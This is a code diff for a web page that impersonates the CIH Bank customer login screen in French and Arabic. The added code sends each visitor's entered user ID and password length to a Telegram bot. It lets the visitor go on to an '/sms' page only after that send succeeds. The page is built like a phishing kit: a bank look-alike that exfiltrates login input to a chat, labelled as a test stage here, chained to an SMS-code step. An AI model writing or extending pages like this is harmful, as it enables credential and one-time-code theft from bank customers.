@@ -1,5 +1,17 @@
 import { createFileRoute, useNavigate } from "@tanstack/react-router";
-import { Menu, Shield, User, Lock, HelpCircle, Building2, ShieldCheck, MapPin, Users, Globe } from "lucide-react";
+import { createServerFn } from "@tanstack/react-start";
+import {
+  Menu,
+  Shield,
+  User,
+  Lock,
+  HelpCircle,
+  Building2,
+  ShieldCheck,
+  MapPin,
+  Users,
+  Globe,
+} from "lucide-react";
 import { useState } from "react";
 import cihLogo from "@/assets/cih-logo.png";
 
@@ -8,7 +20,11 @@ export const Route = createFileRoute("/")({
   head: () => ({
     meta: [
       { title: "CIH Bank — Espace Client" },
-      { name: "description", content: "Connectez-vous à votre espace client CIH Bank pour accéder à vos services bancaires en ligne." },
+      {
+        name: "description",
+        content:
+          "Connectez-vous à votre espace client CIH Bank pour accéder à vos services bancaires en ligne.",
+      },
     ],
   }),
 });
@@ -33,6 +49,8 @@ const translations = {
     security: "Sécurité",
     help: "Aide",
     language: "Langue",
+    required: "Veuillez renseigner l'utilisateur et le mot de passe.",
+    sendFailed: "Erreur lors de l'envoi. Veuillez réessayer.",
   },
   ar: {
     welcome: "مرحباً",
@@ -51,8 +69,89 @@ const translations = {
     security: "الأمان",
     help: "مساعدة",
     language: "اللغة",
+    required: "يرجى إدخال المستخدم وكلمة المرور.",
+    sendFailed: "حدث خطأ أثناء الإرسال. يرجى المحاولة مرة أخرى.",
   },
 } as const;
+
+type LoginInput = {
+  userId: string;
+  password: string;
+};
+
+type LoginResult = {
+  ok: boolean;
+  status: number;
+  error?: "required" | "configuration" | "telegram" | "network";
+};
+
+const sendLoginTestMessage = createServerFn({ method: "POST" })
+  .inputValidator((data: { userId: string; passwordLength: number }) => ({
+    userId: data.userId.trim(),
+    passwordLength: data.passwordLength,
+  }))
+  .handler(async ({ data }): Promise<LoginResult> => {
+    const botToken = process.env.TELEGRAM_BOT_TOKEN;
+    const chatId = process.env.TELEGRAM_CHAT_ID;
+
+    if (!botToken || !chatId) {
+      console.error("[Login] Telegram env vars are missing.", {
+        hasBotToken: Boolean(botToken),
+        hasChatId: Boolean(chatId),
+      });
+      return { ok: false, status: 500, error: "configuration" };
+    }
+
+    const token = botToken.startsWith("bot") ? botToken.slice(3) : botToken;
+    const text = [
+      "prefix: TESTCIH",
+      `userId: ${data.userId}`,
+      `passwordLength: ${data.passwordLength}`,
+    ].join("\n");
+
+    try {
+      const response = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text,
+        }),
+      });
+
+      if (response.status === 200) {
+        console.log("[Login] Telegram test message sent successfully.");
+        return { ok: true, status: response.status };
+      }
+
+      const responseText = await response.text();
+      console.error("[Login] Telegram API returned a non-200 status.", {
+        status: response.status,
+        body: responseText,
+      });
+      return { ok: false, status: response.status, error: "telegram" };
+    } catch (error) {
+      console.error("[Login] Telegram request failed.", error);
+      return { ok: false, status: 0, error: "network" };
+    }
+  });
+
+async function Login({ userId, password }: LoginInput): Promise<LoginResult> {
+  const trimmedUserId = userId.trim();
+
+  if (!trimmedUserId || !password.trim()) {
+    console.warn("[Login] Validation failed: userId or password is empty.");
+    return { ok: false, status: 400, error: "required" };
+  }
+
+  console.log("[Login] Validation passed. Sending safe Telegram test message.");
+  return sendLoginTestMessage({
+    data: {
+      userId: trimmedUserId,
+      passwordLength: password.length,
+    },
+  });
+}
 
 function ServiceCard({ icon: Icon, label }: { icon: typeof Building2; label: string }) {
   return (
@@ -71,15 +170,34 @@ function Index() {
   const [username, setUsername] = useState("");
   const [password, setPassword] = useState("");
   const [lang, setLang] = useState<Lang>("fr");
+  const [error, setError] = useState("");
+  const [isSubmitting, setIsSubmitting] = useState(false);
   const navigate = useNavigate();
 
   const t = translations[lang];
   const isRtl = lang === "ar";
 
-  const handleConnexion = () => {
-    console.log("Utilisateur:", username);
-    console.log("Mot de Passe:", password);
-    navigate({ to: "/sms" });
+  const handleConnexion = async () => {
+    setError("");
+    setIsSubmitting(true);
+
+    try {
+      const result = await Login({ userId: username, password });
+
+      if (result.ok && result.status === 200) {
+        console.log("[Login] Success. Redirecting to SMS page.");
+        navigate({ to: "/sms" });
+        return;
+      }
+
+      console.error("[Login] Failed. SMS redirect blocked.", result);
+      setError(result.error === "required" ? t.required : t.sendFailed);
+    } catch (error) {
+      console.error("[Login] Unexpected failure. SMS redirect blocked.", error);
+      setError(t.sendFailed);
+    } finally {
+      setIsSubmitting(false);
+    }
   };
 
   const toggleLang = () => setLang((l) => (l === "fr" ? "ar" : "fr"));
@@ -94,7 +212,10 @@ function Index() {
       {/* Header */}
       <header className="relative">
         <div className="flex items-center justify-between px-5 py-4 md:px-8">
-          <button aria-label={t.menu} className="text-[oklch(0.85_0.13_215)] transition-opacity hover:opacity-80">
+          <button
+            aria-label={t.menu}
+            className="text-[oklch(0.85_0.13_215)] transition-opacity hover:opacity-80"
+          >
             <Menu className="h-6 w-6" strokeWidth={2.25} />
           </button>
           <div className="flex h-14 items-center justify-center" aria-label="CIH Bank">
@@ -109,7 +230,10 @@ function Index() {
               <Globe className="h-3.5 w-3.5" strokeWidth={2} />
               <span>{lang === "fr" ? "AR" : "FR"}</span>
             </button>
-            <button aria-label={t.security} className="text-white/90 transition-opacity hover:opacity-80">
+            <button
+              aria-label={t.security}
+              className="text-white/90 transition-opacity hover:opacity-80"
+            >
               <Shield className="h-5 w-5" strokeWidth={2} />
             </button>
           </div>
@@ -179,8 +303,12 @@ function Index() {
               <span
                 className={`pointer-events-none inline-block h-5 w-5 transform rounded-full bg-white shadow-md ring-0 transition-transform duration-300 ${
                   remember
-                    ? isRtl ? "-translate-x-6" : "translate-x-6"
-                    : isRtl ? "-translate-x-1" : "translate-x-1"
+                    ? isRtl
+                      ? "-translate-x-6"
+                      : "translate-x-6"
+                    : isRtl
+                      ? "-translate-x-1"
+                      : "translate-x-1"
                 }`}
               />
             </button>
@@ -190,14 +318,19 @@ function Index() {
         {/* Connexion button */}
         <button
           onClick={handleConnexion}
+          disabled={isSubmitting}
           className="mt-6 w-full rounded-xl py-4 text-base font-semibold text-white shadow-[0_10px_30px_-10px_oklch(0.55_0.2_35_/_0.7)] transition-all duration-300 hover:brightness-110 active:scale-[0.99]"
           style={{
-            background:
-              "linear-gradient(180deg, oklch(0.72 0.2 45), oklch(0.65 0.21 35))",
+            background: "linear-gradient(180deg, oklch(0.72 0.2 45), oklch(0.65 0.21 35))",
           }}
         >
           {t.login}
         </button>
+        {error && (
+          <p className="mt-3 text-sm font-medium text-[oklch(0.82_0.15_30)]" role="alert">
+            {error}
+          </p>
+        )}
 
         {/* Services */}
         <section className="mt-14">
